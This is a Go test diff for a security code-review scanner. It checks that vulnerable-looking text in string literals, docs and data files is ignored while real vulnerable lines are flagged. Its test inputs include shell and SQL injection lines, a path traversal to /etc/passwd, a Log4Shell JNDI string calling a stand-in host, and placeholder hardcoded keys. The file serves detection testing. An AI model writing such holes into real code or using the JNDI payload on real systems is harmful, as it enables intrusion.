@@ -219,3 +219,93 @@ func TestCatalogNoisyRuleTightening(t *testing.T) {
 		}
 	}
 }
+
+func TestCatalogStringLiteralFalsePositivesAndRecall(t *testing.T) {
+	eval, err := NewEvaluator(DefaultCatalog())
+	if err != nil {
+		t.Fatalf("failed compiling default catalog: %v", err)
+	}
+	reviewID, wsID := uuid.New(), uuid.New()
+	evalLine := func(path, content string) []models.CodeFinding {
+		return eval.EvaluatePatches(reviewID, wsID, []*diff.FilePatch{{
+			NewPath: path,
+			Hunks:   []diff.Hunk{{Lines: []diff.DiffLine{{Type: diff.LineAddition, NewLineNo: 10, Content: content}}}},
+		}})
+	}
+
+	// Hard negatives in NON-TEST production files and docs must yield 0 findings.
+	hardNegatives := []struct {
+		name string
+		path string
+		line string
+	}{
+		{"go fatal path traversal msg", "src/reporter.go", `t.Fatal("expected path traversal finding for fs.readFile(req.query.path)")`},
+		{"go log exec.Command msg", "src/reporter.go", `log.Printf("exec.Command(\"sh\", \"-c\", x)")`},
+		{"go raw backtick shStatic", "src/check_examples.go", "shStatic := `cmd := exec.Command(\"sh\", \"-c\", \"echo ok\")`"},
+		{"go quoted httpClosed", "src/check_examples.go", `httpClosed := "resp, err := http.Get(url)\ndefer resp.Body.Close()"`},
+		{"go raw backtick javaCall", "src/check_examples.go", "javaCall := `Object o = in.readObject();`"},
+		{"go SQL-like literal in non-SQL code", "src/reporter.go", `msg := "fmt.Sprintf(\"SELECT * FROM users WHERE id = %s\", id)"`},
+		{"go blank multi-return call", "src/runner.go", `_, _ = rf.Execute(ctx, args)`},
+		{"cpp map update(params)", "src/file.cpp", `self.params.update(params)`},
+		{"python dict update(params)", "src/file.py", `self.params.update(params)`},
+		{"python bare open(filename)", "src/file.py", `f = open(filename)`},
+		{"js stringified eval", "src/docs.js", `const msg = "eval(req.body)";`},
+		{"python stringified subprocess", "src/docs.py", `msg = "subprocess.run(cmd, shell=True)"`},
+		{"markdown exec.Command", "docs/guide.md", `cmd := exec.Command("sh", "-c", userInput)`},
+		{"mdx readObject", "docs/security.mdx", `Object o = in.readObject();`},
+		{"txt readFile", "notes.txt", `fs.readFile(req.query.path)`},
+		{"json code snippet", "fixtures.json", `{"code": "in.readObject()"}`},
+		{"csv code snippet", "samples.csv", `fs.readFile(req.query.path)`},
+		{"lock code snippet", "go.lock", `exec.Command("sh", "-c", userInput)`},
+	}
+	for _, tc := range hardNegatives {
+		t.Run("neg_"+tc.name, func(t *testing.T) {
+			if fs := evalLine(tc.path, tc.line); len(fs) != 0 {
+				t.Fatalf("expected 0 findings for %s (%q), got %+v", tc.path, tc.line, fs)
+			}
+		})
+	}
+
+	// Paired true positives in real production paths must STILL trigger.
+	truePositives := []struct {
+		name      string
+		path      string
+		line      string
+		wantTitle string
+	}{
+		{"go exec.Command sh -c", "pkg/runner/exec.go", `cmd := exec.Command("sh", "-c", userInput)`, "Shell Command Injection Vulnerability"},
+		{"go SQL format injection", "pkg/db/q.go", `q := fmt.Sprintf("SELECT * FROM users WHERE id = %s", userID)`, "SQL Injection via String Formatting"},
+		{"go ignored err", "pkg/db/repo.go", `_ = err`, "Unhandled Function Error Return Value (_ = err)"},
+		{"go http.Get missing close", "pkg/client/fetch.go", `resp, err := http.Get(url)`, "HTTP Response Body Not Closed"},
+		{"go unexported json tag", "pkg/dto/user.go", "    secret string `json:\"secret\"`", "JSON Tag on Unexported Lowercase Struct Field"},
+		{"js fs.readFile req.query.path", "src/server/files.js", `fs.readFile(req.query.path)`, "Directory and Path Traversal Vulnerability"},
+		{"go os.Open relative traversal", "pkg/files/read.go", `f, err := os.Open("../etc/passwd")`, "Directory and Path Traversal Vulnerability"},
+		{"java in.readObject()", "src/main/java/Loader.java", `Object o = in.readObject();`, "Insecure Deserialization of Untrusted Data"},
+		{"python subprocess shell=True", "scripts/deploy.py", `subprocess.run(f"echo {user_input}", shell=True)`, "Subprocess Invoked with shell=True"},
+		{"python django raw f-string", "app/views.py", `User.objects.raw(f"SELECT * FROM t WHERE id={uid}")`, "SQL Injection via Django raw() or extra() with Format Strings"},
+		{"ts jwt hardcoded secret", "src/auth/jwt.ts", `jwt.sign(payload, "hardcoded-super-secret")`, "Hardcoded Secret in jwt.sign() or jwt.verify()"},
+		{"ts prototype pollution", "src/merge.ts", `target["__proto__"] = val;`, "Prototype Pollution via __proto__ or Object.assign"},
+		{"java ecb cipher", "src/Crypto.java", `Cipher.getInstance("AES/ECB/PKCS5Padding")`, "Insecure Electronic Codebook (ECB) Cipher Mode"},
+		{"java log4shell jndi", "src/Log.java", `String p = "${jndi:ldap://evil.example/a}";`, "Log4Shell JNDI Lookup Pattern (CVE-2021-44228)"},
+		{"hardcoded api secret in string", "src/config.ts", `const api_key = "example_synthetic_test_value_0000000000"`, "Hardcoded High-Entropy API Secret"},
+		{"hardcoded api secret go short decl", "pkg/config/cfg.go", `api_key := "example_synthetic_test_value_0000000000"`, "Hardcoded High-Entropy API Secret"},
+		{"hardcoded aws key in python", "app/aws.py", `AWS_KEY = "AKIAIOSFODNN7EXAMPLE"`, "Hardcoded AWS Access Key"},
+		{"hardcoded github pat in go", "pkg/gh/token.go", `tok := "ghp_1234567890abcdefghijklmnopqrstuvwxyz"`, "Hardcoded GitHub Personal Access Token"},
+		{"mixed literal and real exec.Command", "pkg/runner/exec.go", `log.Printf("exec.Command(\"sh\", \"-c\", x)"); cmd := exec.Command("sh", "-c", userInput)`, "Shell Command Injection Vulnerability"},
+	}
+	for _, tc := range truePositives {
+		t.Run("pos_"+tc.name, func(t *testing.T) {
+			fs := evalLine(tc.path, tc.line)
+			found := false
+			for _, f := range fs {
+				if f.Title == tc.wantTitle {
+					found = true
+					break
+				}
+			}
+			if !found {
+				t.Fatalf("expected finding %q for %s (%q), got %+v", tc.wantTitle, tc.path, tc.line, fs)
+			}
+		})
+	}
+}
